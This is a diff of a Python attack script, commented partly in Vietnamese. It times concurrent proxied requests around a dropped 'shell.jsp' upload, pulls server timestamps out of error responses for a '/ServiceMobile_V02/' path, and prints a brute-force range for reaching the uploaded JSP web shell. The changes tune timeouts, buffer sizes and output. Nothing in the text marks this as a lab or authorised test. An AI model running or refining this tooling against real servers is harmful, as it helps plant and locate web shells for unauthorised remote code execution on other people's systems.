@@ -55,6 +55,7 @@ FILEPATH = "470544/1798527414820_ef8b7995-aa79-40f2-895d-36fb77b59cff.jsp"
 
 def connect_via_proxy():
     s = socket.socket()
+    s.settimeout(10)
     s.connect(PROXY)
     s.send(f"CONNECT {TARGET_HOST}:{TARGET_PORT} HTTP/1.1\r\nHost: {TARGET_HOST}:{TARGET_PORT}\r\n\r\n".encode())
     resp = s.recv(4096)
@@ -62,16 +63,16 @@ def connect_via_proxy():
         raise Exception(f"Proxy CONNECT failed: {resp}")
     return s
 
-def recv_all(s, timeout=5):
-    s.settimeout(timeout)
+def recv_all(s):
+    s.settimeout(10)
     data = b""
     while True:
         try:
-            chunk = s.recv(8192)
+            chunk = s.recv(16384)
             if not chunk:
                 break
             data += chunk
-        except socket.timeout:
+        except (socket.timeout, ConnectionError):
             break
     return data.decode(errors='ignore')
 
@@ -97,19 +98,24 @@ def send_probe(name, order):
     req = make_request("/shell.jsp")
     barrier.wait()
     if order == 3:
-        time.sleep(0.001)
+        time.sleep(0.002)
     s.send(req)
-    results[name] = recv_all(s)
+    resp = recv_all(s)
     s.close()
+    results[name] = resp
+    # In ngay khi nhận được
+    print(f"\n=== {name} ({len(resp)} bytes) ===")
+    print(resp[-600:])  # in 600 ký tự cuối (chứa body)
 
 def send_drop(name):
     s = connect_via_proxy()
     req = make_request("shell.jsp")
     barrier.wait()
-    time.sleep(0.0005)
+    time.sleep(0.001)
     s.send(req)
-    s.close()  # DROP!
+    s.close()
     results[name] = "DROPPED"
+    print(f"\n=== {name} ===\nDROPPED")
 
 t1 = threading.Thread(target=send_probe, args=("before", 1))
 t2 = threading.Thread(target=send_drop,  args=("real",))
@@ -118,27 +124,24 @@ t3 = threading.Thread(target=send_probe, args=("after", 3))
 t1.start(); t2.start(); t3.start()
 t1.join();  t2.join();  t3.join()
 
-print("=== Before ===")
-print(results["before"])
-print("\n=== Real ===")
-print(results["real"])
-print("\n=== After ===")
-print(results["after"])
-
-# Parse timestamps từ cả 2 error response
+# Parse timestamps
 all_resp = results.get("before","") + results.get("after","")
 timestamps = re.findall(r'ServiceMobile_V02/(\d{13})', all_resp)
-if len(timestamps) >= 2:
-    t_min = min(int(t) for t in timestamps)
-    t_max = max(int(t) for t in timestamps)
-    print(f"\n[*] T_before = {timestamps[0]}")
-    print(f"[*] T_after  = {timestamps[-1]}")
-    print(f"[*] File = {{T}}shell.jsp, T trong ({t_min}, {t_max})")
+if timestamps:
+    ts = [int(t) for t in timestamps]
+    t_min, t_max = min(ts), max(ts)
+    print(f"\n{'='*50}")
+    print(f"[*] T_before = {ts[0] if len(ts)>0 else '?'}")
+    print(f"[*] T_after  = {ts[-1] if len(ts)>1 else '?'}")
     print(f"[*] Range: {t_max - t_min} ms")
-    print(f"[*] Brute: GET /ServiceMobile_V02/{{T}}shell.jsp (T = {t_min+1}..{t_max-1})")
-elif len(timestamps) == 1:
-    t = int(timestamps[0])
-    print(f"\n[*] Chỉ lấy được 1 timestamp: {t}")
-    print(f"[*] Brute range: {t-100}..{t+100}")
+    print(f"[*] Brute: GET /ServiceMobile_V02/{{T}}shell.jsp")
+    print(f"    T = {t_min}..{t_max}")
 else:
-    print("\n[!] Không tìm thấy timestamp trong response")
+    print("\n[!] Không tìm thấy timestamp!")
+    print("[!] Check response body:")
+    for name in ["before", "after"]:
+        r = results.get(name, "")
+        if "FileNotFoundException" in r or "timestamp" in r:
+            print(f"  [{name}] có error info")
+        else:
+            print(f"  [{name}] length={len(r)}, last 200: {r[-200:]}")
